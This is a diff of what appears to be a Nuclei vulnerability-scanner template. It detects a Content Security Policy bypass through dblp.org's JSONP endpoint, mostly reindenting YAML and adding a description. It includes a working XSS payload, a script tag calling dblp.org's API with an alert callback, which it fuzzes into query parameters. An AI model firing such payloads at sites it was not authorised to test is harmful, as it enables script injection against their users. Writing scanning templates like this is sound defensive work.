@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,dblp,vuln
 
+  description: A weakness was found in the Content Security Policy (CSP) configuration related to DBLP, allowing it to be bypassed. This could enable attackers to inject malicious scripts into the website. The IT team should review and update the CSP settings.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "dblp.org"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "dblp.org"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: dblp_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: dblp_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://dblp.org/search/venue/api?q=&h=1000&c=0&rd=1a&format=jsonp&callback=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://dblp.org/search/venue/api?q=&h=1000&c=0&rd=1a&format=jsonp&callback=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "dblp_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "dblp_csp_xss == true"
 # digest: 4a0a00473045022100e71c778e6916b00b1c4c04ba66cb2d8a4d24c806ad8ba1e8da7c0b34b429a535022031ca804a783eed70071c41d3e655abbb667d1081c189e85e8f0fed74d8cf7394:922c64590222798bb761d5b6d8e72950
